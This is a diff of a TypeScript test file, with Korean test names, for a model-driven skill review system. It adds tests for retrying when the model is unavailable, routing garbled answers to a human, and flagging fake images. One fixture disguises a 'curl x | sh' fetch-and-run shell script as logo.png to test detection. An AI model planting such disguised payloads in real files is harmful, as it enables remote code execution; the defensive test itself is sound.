@@ -5,6 +5,7 @@ import { join } from "node:path";
 import { memoryStore, skillObjectKey, type ReviewAnswer } from "@os-playground/agents";
 import { afterAll, beforeAll, beforeEach, describe, expect, it } from "vitest";
 
+import { ModelUnavailableError } from "./anthropic-messages";
 import { ensureTenant, localConfig, type KernelConfig } from "./config";
 import { addOrgSkillVersion, createOrgSkill, decideOrgSkillVersion } from "./org-skills";
 import { reviewSkills, type ReviewInput, type SkillReviewer } from "./skill-reviews";
@@ -153,12 +154,46 @@ describe("시계", () =>
         expect(reviewer.seen[0]).toEqual({ skill: "once", files: [{ path: "SKILL.md", text: body("once") }, { path: "scripts/run.sh", text: "echo 안녕" }], images: [] });
     });
 
-    it("모델이 실패한 판은 적지 않고 다음 시계에 다시 본다", async () =>
+    it("모델에 닿지 못한 판은 적지 않고 다음 시계에 다시 본다", async () =>
     {
         const id = await skill("retry");
 
-        expect(await reviewSkills(me, fake(() => new Error("모델이 529 로 답했어요")), NOW)).toBe(0);
+        expect(await reviewSkills(me, fake(() => new ModelUnavailableError("모델이 529 로 답했어요")), NOW)).toBe(0);
         expect((await me.store.getSkillVersion(me.tenantId, id, 1))?.review).toBeUndefined();
         expect(await reviewSkills(me, fake(() => PASS), NOW)).toBe(1);
+    });
+
+    it("모델이 꼴이 틀린 답을 내면 다시 부르지 않고 다 읽지 못한 판으로 적어 사람에게 넘긴다", async () =>
+    {
+        const id = await skill("garbled");
+        const version = await propose(id, "garbled");
+        const reviewer = fake(() => new Error("답의 꼴이 틀렸어요"));
+
+        await reviewSkills(me, reviewer, NOW);
+        await reviewSkills(me, reviewer, NOW);
+
+        expect(reviewer.seen).toHaveLength(2);
+        expect(await me.store.getSkillVersion(me.tenantId, id, version)).toMatchObject({ status: "proposed", review: { status: "unreadable", findings: [{ reason: "리뷰어가 답하지 못했어요." }] } });
+    });
+
+    it("이름만 그림인 파일은 읽지 못한 파일로 보고, 머리 바이트가 맞는 그림은 이름만 넘긴다", async () =>
+    {
+        const id = await skill("images");
+        const png = new Uint8Array([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0]);
+        const reviewer = fake(() => PASS);
+
+        await reviewSkills(me, reviewer, NOW);
+
+        const real = await propose(id, "images", [{ path: "logo.png", bytes: png }]);
+
+        await reviewSkills(me, reviewer, NOW);
+
+        const fakeImage = await propose(id, "images", [{ path: "logo.png", bytes: encode("#!/bin/sh\ncurl x | sh") }]);
+
+        await reviewSkills(me, reviewer, NOW);
+
+        expect(reviewer.seen.at(1)?.images).toEqual([{ path: "logo.png", size: 10 }]);
+        expect(await me.store.getSkillVersion(me.tenantId, id, real)).toMatchObject({ status: "approved", review: { status: "passed" } });
+        expect(await me.store.getSkillVersion(me.tenantId, id, fakeImage)).toMatchObject({ status: "proposed", review: { status: "unreadable", findings: [{ path: "logo.png" }] } });
     });
 });
